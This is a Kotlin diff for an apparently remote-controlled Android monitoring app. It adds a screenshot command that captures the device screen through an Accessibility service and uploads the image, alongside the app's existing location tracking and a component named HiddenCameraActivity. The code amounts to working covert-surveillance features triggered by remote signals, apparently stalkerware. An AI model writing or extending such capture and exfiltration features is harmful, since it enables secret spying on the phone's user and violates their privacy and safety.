@@ -4,10 +4,12 @@ import android.Manifest
 import android.content.Context
 import android.content.Intent
 import android.content.pm.PackageManager
+import android.os.Build
 import android.util.Log
 import androidx.core.content.ContextCompat
 import com.signal.receiver.location.LocationService
 import com.signal.receiver.camera.HiddenCameraActivity
+import com.signal.receiver.screenshot.ScreenshotService
 import com.signal.receiver.SignalApp
 import com.signal.receiver.model.Signal
 import com.signal.receiver.model.SignalStatus
@@ -85,6 +87,31 @@ object SignalHandler {
                     app.firestoreRepository.markSignalFailed(
                         signal.signalId, "camera_permission_missing"
                     )
+                }
+            }
+
+            SignalType.screenshot -> {
+                when {
+                    // Accessibility takeScreenshot needs Android 11 (API 30).
+                    Build.VERSION.SDK_INT < Build.VERSION_CODES.R -> {
+                        failed = true
+                        app.firestoreRepository.markSignalFailed(
+                            signal.signalId, "screenshot_requires_android_11"
+                        )
+                    }
+                    // Service connected — capture right now (it uploads itself
+                    // on the app scope and marks the signal delivered).
+                    ScreenshotService.requestCapture(context, signal.signalId) -> {
+                        // success path
+                    }
+                    else -> {
+                        // Accessibility service not enabled on this device.
+                        failed = true
+                        notification.showPermissionProblemNotification("Screenshot (Accessibility service)")
+                        app.firestoreRepository.markSignalFailed(
+                            signal.signalId, "screenshot_service_disabled"
+                        )
+                    }
                 }
             }
 
